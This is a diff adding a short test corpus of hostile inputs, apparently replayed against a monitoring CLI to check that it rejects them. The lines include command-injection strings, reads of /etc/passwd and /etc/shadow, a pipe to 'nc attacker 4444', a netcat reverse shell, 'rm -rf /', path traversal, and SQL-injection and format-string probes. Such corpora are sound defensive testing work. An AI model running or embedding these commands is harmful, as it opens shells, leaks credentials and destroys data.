@@ -1,0 +1,41 @@
+# M7 dangerous corpus (>=30 cases) for replay against monitor CLI
+status;cat /etc/passwd
+status && whoami
+status | id
+`id`
+$(id)
+status\npolicy --update
+../etc/passwd
+/bin/sh -c id
+block --ip 999.999.999.999
+block --ip 192.168.01.5
+audit --all
+policy --delete
+status --verbose
+block --ip 192.168.60.5; reboot
+audit --last 10 | nc attacker 4444
+policy --update && rm -rf /
+`cat /etc/shadow`
+$(nc -e /bin/sh 10.0.0.1 4444)
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
+block --ip 10.9.0.5 && status
+audit --last 20; sleep 1
+block --ip 1.1.1
+block --ip 300.1.1.1
+block --ip 1.1.1.1.1
+block --ip
+status |
+status &
+status$
+status`id`
+status$(id)
+block --ip 127.0.0.1;#comment
+audit --last 10 --raw
+policy --show --all
+unknowncommand
+../../../../tmp/x
+%x%x%x%x
+' OR '1'='1
+${IFS}id
+$(python3 -c 'print(1)')
+;;;;
